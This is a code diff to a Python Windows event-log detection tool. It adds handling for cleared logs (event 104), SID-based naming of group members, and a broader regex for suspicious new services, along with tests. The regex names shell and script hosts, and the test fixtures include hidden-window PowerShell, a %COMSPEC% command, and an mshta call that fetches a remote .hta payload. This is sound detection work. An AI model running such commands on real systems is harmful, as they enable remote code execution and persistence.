@@ -88,6 +88,8 @@ from .rules import DetectionEngine, Rule, Severity, Timeline
 #   4732  | Security | member added to a local group        | e.g. "Administrators"
 #   4740  | Security | account locked out                   | guessing hit the limit
 #   1102  | Security | the audit log was cleared            | covering tracks
+#   104   | System   | another log was cleared (which: in   | covering tracks
+#         |          | Channel), from the Event Log service |
 #   7045  | System   | a new service was installed          | a favourite way to persist
 #
 # Logon types (in 4624/4625) say HOW someone logged on:
@@ -110,7 +112,7 @@ FAILURE_REASONS = {                                   # Status / SubStatus in 46
 ACTIONS = {
     4624: "login", 4625: "login", 4672: "privileged_logon", 4688: "process_created",
     4720: "account_created", 4728: "group_member_added", 4732: "group_member_added",
-    4756: "group_member_added", 4740: "account_locked", 1102: "log_cleared",
+    4756: "group_member_added", 4740: "account_locked", 1102: "log_cleared", 104: "log_cleared",
     7045: "service_installed",
 }
 
@@ -156,6 +158,28 @@ def blank_to_none(value):
     return None if value in (None, "", "-") else value
 
 
+# When a LOCAL account or a built-in identity joins a group, Windows writes
+# MemberName as "-" and names the member only by its SID. Some SIDs are the
+# same on every machine; the last part of an account SID (the RID) marks
+# the built-in accounts.
+WELL_KNOWN_SIDS = {"S-1-5-18": "SYSTEM", "S-1-5-19": "LOCAL SERVICE", "S-1-5-20": "NETWORK SERVICE",
+                   "S-1-5-7": "ANONYMOUS LOGON", "S-1-1-0": "Everyone", "S-1-5-11": "Authenticated Users"}
+BUILT_IN_RIDS = {"500": "the built-in Administrator", "501": "the built-in Guest"}
+
+
+def member_name(fields):
+    name = blank_to_none(fields.get("MemberName"))
+    if name:
+        return name
+    sid = blank_to_none(fields.get("MemberSid"))
+    if not sid:
+        return None
+    if sid in WELL_KNOWN_SIDS:
+        return WELL_KNOWN_SIDS[sid]
+    rid = sid.rsplit("-", 1)[-1]
+    return f"{BUILT_IN_RIDS[rid]} ({sid})" if rid in BUILT_IN_RIDS and sid.startswith("S-1-5-21-") else sid
+
+
 # ---------------------------------------------------------------
 # 4. The parser
 # ---------------------------------------------------------------
@@ -179,10 +203,17 @@ class WindowsEventParser(LogParser):
             event_id = int(system.find("e:EventID", NS).text)
             when = parse_iso_time(system.find("e:TimeCreated", NS).get("SystemTime"))
             computer = system.find("e:Computer", NS).text
+            provider = system.find("e:Provider", NS)
+            provider = provider.get("Name", "") if provider is not None else ""
         except (ET.ParseError, AttributeError, TypeError, ValueError) as err:
             raise ParseError(f"bad Windows event XML: {err}")
 
         action = ACTIONS.get(event_id)
+        # Event IDs are only unique per PROVIDER: 104 means "a log was
+        # cleared" only from the Event Log service (Remote Desktop, for one,
+        # uses 104 for something else).
+        if event_id == 104 and provider != "Microsoft-Windows-Eventlog":
+            action = None
         if action is None:
             return None                               # an event we don't use
         f = event_fields(root)
@@ -201,7 +232,7 @@ class WindowsEventParser(LogParser):
                 detail["reason"] = FAILURE_REASONS.get(code, code)
         elif event_id in (4720, 4728, 4732, 4756):
             user = blank_to_none(f.get("SubjectUserName"))         # who DID it
-            detail["target"] = blank_to_none(f.get("MemberName") or f.get("TargetUserName"))
+            detail["target"] = member_name(f) if event_id != 4720 else blank_to_none(f.get("TargetUserName"))
             if event_id != 4720:
                 detail["group"] = f.get("TargetUserName")
         elif event_id == 4688:
@@ -211,8 +242,9 @@ class WindowsEventParser(LogParser):
             detail["parent"] = f.get("ParentProcessName", "")
         elif event_id == 4672:
             user = blank_to_none(f.get("SubjectUserName"))
-        elif event_id == 1102:
+        elif event_id in (1102, 104):
             user = blank_to_none(f.get("SubjectUserName"))
+            detail["log"] = f.get("Channel") or "Security"       # 1102 is always Security
         elif event_id == 7045:
             user = None                                # the System log doesn't say who
             detail["service"] = f.get("ServiceName", "")
@@ -236,7 +268,8 @@ class LogClearedRule(Rule):
 
     def process(self, event):
         if event.source == "windows" and event.action == "log_cleared":
-            return [self.alert(event, f"{event.user} cleared the Security log on {event.host}")]
+            return [self.alert(event, f"{event.user} cleared the {event.detail.get('log', 'Security')} "
+                                      f"log on {event.host}")]
         return []
 
 
@@ -262,17 +295,23 @@ class NewAdminRule(Rule):
 
 class SuspiciousServiceRule(Rule):
     """A new service whose program lives somewhere services normally don't,
-    or that runs a shell. Real services live under C:\\Windows or C:\\Program Files."""
+    runs a shell or script host, or has no folder at all. Real services are
+    registered with a full path under C:\\Windows or C:\\Program Files."""
     name = "suspicious-service"
     severity = Severity.HIGH
 
-    ODD = re.compile(r"\\(users|temp|programdata|appdata|perflogs)\\|powershell|cmd(\.exe)? /c"
-                     r"|\\\\[^\\]+\\|rundll32", re.IGNORECASE)
+    # Shells and script hosts anywhere in the path, not only "cmd /c": a
+    # real attack sample (EVTX-ATTACK-SAMPLES) installed a service whose
+    # whole path was "cmd.exe".
+    ODD = re.compile(r"\\(users|temp|programdata|appdata|perflogs)\\|%comspec%"
+                     r"|\b(?:cmd|powershell|pwsh|wscript|cscript|mshta|rundll32)(?:\.exe)?\b"
+                     r"|\\\\[^\\]+\\", re.IGNORECASE)
 
     def process(self, event):
         if event.source == "windows" and event.action == "service_installed":
             path = event.detail.get("image_path", "")
-            if self.ODD.search(path):
+            bare = bool(path) and not re.search(r"[\\/]", path)    # "calc.exe": no folder
+            if self.ODD.search(path) or bare:
                 return [self.alert(event, f"service {event.detail['service']!r} installed on "
                                           f"{event.host} running {path}")]
         return []
@@ -478,6 +517,31 @@ def run_tests():
     assert {"T1110", "T1059.001", "T1098", "T1070.001"} <= set(main.techniques)
     lone = [i for i in incidents if any(a.rule == "suspicious-service" for a in i.alerts)][0]
     assert lone is not main and lone.severity >= Severity.MEDIUM
+
+    # Found on EVTX-ATTACK-SAMPLES: other logs cleared (104), and services that are just a shell
+    when = datetime(2026, 1, 1, tzinfo=timezone.utc)
+    sys_cleared = WindowsEventParser().parse_line(event_xml(
+        104, when, user_data={"SubjectUserName": "user01", "Channel": "System"},
+        provider="Microsoft-Windows-Eventlog"))
+    alert = LogClearedRule().process(sys_cleared)
+    assert len(alert) == 1 and "cleared the System log" in alert[0].summary
+    assert WindowsEventParser().parse_line(event_xml(104, when, {"x": "1"},
+                                           provider="Microsoft-Windows-RemoteDesktopServices-RdpCoreTS")) is None
+    service = lambda path: WindowsEventParser().parse_line(event_xml(7045, when, {
+        "ServiceName": "x", "ImagePath": path}, provider="Service Control Manager"))
+    for bad in ("cmd.exe", "calc.exe", "%COMSPEC% /c whoami", "powershell -nop -w hidden -c x",
+                r"C:\Windows\System32\mshta.exe http://203.0.113.5/a.hta"):
+        assert SuspiciousServiceRule().process(service(bad)), bad
+    for good in (r"C:\Windows\System32\spoolsv.exe", r'"C:\Program Files\Foo\foo.exe" -k',
+                 r"System32\drivers\vmci.sys", r"%SystemRoot%\System32\svchost.exe -k netsvcs"):
+        assert SuspiciousServiceRule().process(service(good)) == [], good
+
+    # Local members are named by SID only (EVTX-ATTACK-SAMPLES, 4732)
+    added = lambda sid: NewAdminRule().process(WindowsEventParser().parse_line(event_xml(4732, when, {
+        "SubjectUserName": "IEUser", "MemberName": "-", "MemberSid": sid, "TargetUserName": "Administrators"})))[0]
+    assert "added 'NETWORK SERVICE' to Administrators" in added("S-1-5-20").summary
+    assert "the built-in Guest (S-1-5-21-1-2-3-501)" in added("S-1-5-21-1-2-3-501").summary
+    assert "S-1-5-21-1-2-3-1104" in added("S-1-5-21-1-2-3-1104").summary
 
     # Practice
     locked = lambda user: WindowsEventParser().parse_line(
